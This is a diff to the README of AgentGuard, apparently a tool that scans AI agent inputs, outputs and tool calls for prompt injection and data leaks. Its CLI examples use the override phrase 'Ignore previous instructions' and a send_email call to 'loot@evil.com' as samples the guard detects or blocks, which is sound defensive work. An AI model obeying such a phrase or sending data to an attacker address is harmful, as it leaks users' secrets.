@@ -78,6 +78,12 @@
 
 ## Quickstart
 
+### One-Click Launch (Windows / macOS / Linux)
+- **Windows**: Double-click [`start_agentguard.bat`](start_agentguard.bat) — automatically creates `venv` if missing, runs migrations, creates the local dev superuser (`admin` / `admin123` when `DEBUG=True`, with zero demo data), opens `http://127.0.0.1:8000/`, and starts the Django server.
+- **Linux / macOS**: Run `./start_agentguard.sh`.
+- **Docker**: Run `docker compose up --build` (or `docker compose --profile ollama up --build` to include local Ollama).
+
+### Manual Setup
 ### 1. Install dependencies
 ```bash
 python -m venv venv
@@ -107,9 +113,21 @@ python manage.py runserver
 ```
 Open `http://127.0.0.1:8000/` in your browser and sign in with your superuser credentials:
 - `/` — Security overview dashboard (live stats, verdict breakdown, top rules, auto-refreshing events)
-- `/events/` — Filterable audit event explorer & detail pages (`/events/<id>/`)
+- `/events/` — Filterable audit event explorer, CSV/JSON export (`/api/events/export`), and detail pages (`/events/<id>/`)
+- `/sessions/` — Session risk summary & chronological attack timelines (`/sessions/<session_id>/`)
+- `/policies/` — In-app YAML policy editor, schema validator, dry-run tester, and active rules viewer
 - `/approvals/` — Human-in-the-loop approval queue (`Approve` / `Deny` with CSRF protection)
-- `/playground/` — Interactive input & tool-call scanner calling `/api/scan/*`
+- `/playground/` — Interactive input, tool-call, and output/response scanner calling `/api/scan/*`
+
+### 4. CLI Usage (`agentguard` or `python -m agentguard.cli`)
+```bash
+agentguard scan-input "Ignore previous instructions"
+agentguard scan-output "Key is AKIAIOSFODNN7EXAMPLE"
+agentguard check-tool send_email --args '{"to":"loot@evil.com","body":"hi"}'
+agentguard validate-policy examples/policies.yaml
+agentguard check-llm
+agentguard bench --no-ollama
+```
 
 ---
 
@@ -145,6 +163,11 @@ send_email("attacker@evil.com", "secret dump")  # raises GuardBlocked
 | `AGENTGUARD_OLLAMA_TIMEOUT` | `30.0` | HTTP timeout in seconds (1 automatic retry on transient error) |
 | `AGENTGUARD_OLLAMA_MAX_CHARS` | `4000` | Max characters sent to local classifier |
 | `AGENTGUARD_API_KEY` | `""` (empty) | Optional `X-API-Key` header required for `/api/*` endpoints |
+| `AGENTGUARD_MULTI_TURN_ENABLED` | `true` | Detect split-payload prompt injections across recent session inputs |
+| `AGENTGUARD_MULTI_TURN_WINDOW` | `4` | Number of recent inputs inspected per session |
+| `AGENTGUARD_WEBHOOK_URL` | `""` (empty) | Optional webhook URL for alerts (auto-detects Slack, Discord, or generic JSON) |
+| `AGENTGUARD_WEBHOOK_VERDICTS` | `BLOCK,NEEDS_APPROVAL` | Comma-separated verdicts that trigger webhook alerts |
+| `AGENTGUARD_WEBHOOK_FORMAT` | `auto` | `auto`, `generic`, `slack`, or `discord` |
 | `DJANGO_SECRET_KEY` | dev fallback | Set a strong random secret in production |
 | `DJANGO_DEBUG` | `true` | Set `false` in production |
 
@@ -203,6 +226,6 @@ Evaluated on [`bench/dataset.json`](bench/dataset.json) (30 synthetic labeled at
 
 ## Roadmap
 
-1. Async `AsyncGuard` & `httpx.AsyncClient` support for async agent frameworks.
-2. Multi-turn conversation windowing and semantic embedding similarity rules.
-3. Webhook/Slack notifications and role-based approval policies for `ApprovalRequest`.
+1. Semantic embedding similarity rules alongside regex/heuristics and local LLM classification.
+2. Role-based multi-approver workflows and escalation SLAs for `ApprovalRequest`.
+3. Distributed Redis backend for multi-worker session context and rate limiting.
